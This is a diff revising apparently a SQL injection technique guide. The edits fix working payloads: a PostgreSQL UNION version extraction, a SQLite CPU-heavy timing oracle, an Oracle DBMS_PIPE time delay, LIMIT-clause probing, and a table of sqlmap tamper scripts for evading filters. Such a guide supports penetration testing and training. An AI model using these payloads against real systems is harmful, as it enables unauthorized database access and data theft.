@@ -611,10 +611,10 @@ UNION columns must be type-compatible, and PostgreSQL will not silently coerce a
 A `UNION types integer and character varying cannot be matched` error tells you the position is integer-typed: that error is progress, not failure. Replace the marker with a cast to force a value through a numeric position when the display field is numeric:
 
 ```sql
--1 UNION SELECT NULL, CAST((SELECT SUBSTRING(VERSION(),12,4)) AS int), NULL--
+-1 UNION SELECT NULL, CAST((SELECT SUBSTRING(VERSION(),12,2)) AS int), NULL--
 ```
 
-That renders `15.4` only if it casts; version slices that do not cast need the error channel instead. Choose the channel per position, and record which channel proved which fact.
+That renders `15`, the major version, because the slice is purely numeric. A slice such as `15.4` cannot cast to `int` in PostgreSQL — the cast raises an error instead of rendering, so non-numeric slices belong to the error channel, not the union channel. Choose the channel per position, and record which channel proved which fact.
 
 Useful PostgreSQL specifics:
 
@@ -895,11 +895,14 @@ There is no `SLEEP`. Timing oracles use expensive computation whose cost scales 
 
 ```sql
 1 AND (CASE WHEN (SELECT SUBSTR(sqlite_version(),1,1)='3')
-           THEN (SELECT COUNT(*) FROM (SELECT 1 UNION ALL SELECT 2 UNION ALL SELECT 3) a,
-                                      (SELECT 1 UNION ALL SELECT 2 UNION ALL SELECT 3) b,
-                                      (SELECT 1 UNION ALL SELECT 2 UNION ALL SELECT 3) c)
+           THEN (WITH RECURSIVE a(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM a WHERE x < 500),
+                                  b(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM b WHERE x < 500),
+                                  c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x < 500)
+                 SELECT COUNT(*) FROM a, b, c)
            ELSE 0 END) >= 0
 ```
+
+Each recursive CTE generates 500 rows, so the cross join counts 500³ (125,000,000) combinations — seconds of CPU when the condition is true, while the false branch returns `0` immediately because `CASE` does not evaluate the unchosen branch. Calibrate the 500 like any other delay: start at 100 (1,000,000 combinations), measure against baseline jitter, and raise it only until the true-branch delay clears that jitter.
 
 Cross-joining generated rows multiplies cost; `RANDOMBLOB` is the other standard primitive:
 
@@ -1091,10 +1094,10 @@ Oracle:
 
 ```sql
 1 AND 1=(SELECT CASE WHEN (SELECT USER FROM dual)='LABAPP'
-                     THEN DBMS_LOCK.SLEEP(2) ELSE 0 END FROM dual)
+                     THEN DBMS_PIPE.RECEIVE_MESSAGE('muse',2) ELSE 0 END FROM dual)
 ```
 
-`DBMS_LOCK.SLEEP` needs an execute grant that many application accounts lack (ORA-00904 or a privileges error is the tell). The fallback is `UTL_HTTP` to a slow controlled endpoint or a heavy analytic query. `DBMS_SESSION.SLEEP` (18c and later) is the modern spelling with the same grant considerations.
+`DBMS_PIPE.RECEIVE_MESSAGE` is a SQL-callable function: it waits up to the timeout in seconds for a message on the named pipe and returns a status code (`1` on timeout, which is why the true branch above compares equal to `1`). No sender ever writes to the `muse` pipe, so the true branch always waits the full 2 seconds and the false branch returns at once. Calling it requires `EXECUTE` on `DBMS_PIPE`, which is granted to `PUBLIC` by default, so most application accounts can use it. The fallback, where it is revoked, is a heavy analytic query.
 
 SQLite: heavy computation only, as covered in the SQLite deep dive.
 
@@ -1566,10 +1569,10 @@ LIMIT injection appears where a driver or language historically could not bind l
 
 ```sql
 LIMIT 1; -- stacked form, driver-dependent
-LIMIT (CASE WHEN (1=1) THEN 1 ELSE 10 END)   -- accepted on MySQL as an expression in some versions/contexts; verify per version
+LIMIT (CASE WHEN (1=1) THEN 1 ELSE 10 END)   -- expression-valued LIMIT: PostgreSQL and SQLite accept expressions here; MySQL does not
 ```
 
-More portable is arithmetic: a `pageSize` of `5-3` returning 2 rows proves expression evaluation in a numeric position. On PostgreSQL, `LIMIT ALL` and expression forms differ by version; on SQL Server the equivalent surface is `TOP (n)` and `OFFSET n ROWS FETCH NEXT m ROWS`, both of which accept variables and, in `TOP`, parenthesized expressions. A row-count differential is the oracle: choose expressions whose results differ by an amount the UI displays (total pages, "showing X of Y").
+Arithmetic is the simpler expression test where expressions are allowed: a `pageSize` of `5-3` returning 2 rows proves expression evaluation in a numeric position on PostgreSQL and SQLite. MySQL accepts neither form — its `LIMIT` takes only integer constants, or a placeholder in a prepared statement — so a concatenated MySQL limit slot is tested by swapping one integer literal for another. On PostgreSQL, `LIMIT ALL` and expression forms differ by version; on SQL Server the equivalent surface is `TOP (n)` and `OFFSET n ROWS FETCH NEXT m ROWS`, both of which accept variables and, in `TOP`, parenthesized expressions. A row-count differential is the oracle: choose expressions whose results differ by an amount the UI displays (total pages, "showing X of Y").
 
 ### Identifiers: table, column, and schema positions
 
@@ -1723,7 +1726,8 @@ sqlmap ships tamper scripts under `tamper/`; each transforms payloads in transit
 | Tamper script | Transformation | Diagnostic use |
 |---|---|---|
 | `space2comment` | Replaces spaces with `/**/` | Filter requires literal spaces |
-| `space2dash` | Space → `--` plus newline style separator (MySQL-oriented) | Space filtering |
+| `space2dash` | Space → `--` plus a random string and newline (MSSQL/SQLite) | Space filtering |
+| `space2mysqldash` | Space → `--` plus newline (MySQL) | Space filtering |
 | `space2hash` | Space → `#` plus newline (MySQL) | Space filtering |
 | `space2mssqlblank` | Space → random blank characters valid for SQL Server | Whitespace-class filters |
 | `space2mysqlblank` | Same idea, MySQL blank set | Whitespace-class filters |
